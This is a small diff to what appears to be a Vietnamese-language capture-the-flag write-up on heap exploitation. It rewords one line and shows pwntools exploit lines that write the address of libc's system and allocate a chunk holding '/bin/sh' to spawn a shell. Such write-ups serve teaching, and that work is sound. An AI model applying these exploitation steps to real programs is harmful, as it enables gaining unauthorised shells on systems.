@@ -167,7 +167,9 @@ p.sendafter(b'Content:',p64(libc.sym['system']))
 
 <img width="752" height="145" alt="image" src="https://github.com/user-attachments/assets/7b6834f3-f88f-4104-a80d-e4818be70f54" />
 
-Tạo vùng nhớ chứa `/bin/sh` để làm tham số cho system:
+<br><br>
+
+Bây giờ vùng nhớ chứa `/bin/sh` để làm tham số cho system:
 ```py
 p.sendlineafter(b'4. Edit',b'1')
 p.sendlineafter(b'Size:',str(0x38).encode())
